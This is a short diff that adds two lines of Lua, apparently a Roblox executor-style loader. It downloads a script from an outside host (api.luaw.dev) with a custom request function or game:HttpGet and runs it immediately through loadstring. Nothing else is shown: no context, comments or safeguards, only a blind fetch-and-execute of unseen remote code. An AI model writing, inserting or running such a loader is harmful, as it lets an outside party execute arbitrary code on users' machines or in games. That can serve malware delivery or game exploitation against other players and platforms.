@@ -1,0 +1,2 @@
+local _u = "https://api.luaw.dev/scripts/2f55a3f3547550aad7956e5e4143c553.lua"
+loadstring(_req and _req({Url=_u,Headers={["User-Agent"]="R"}}).Body or game:HttpGet(_u))()
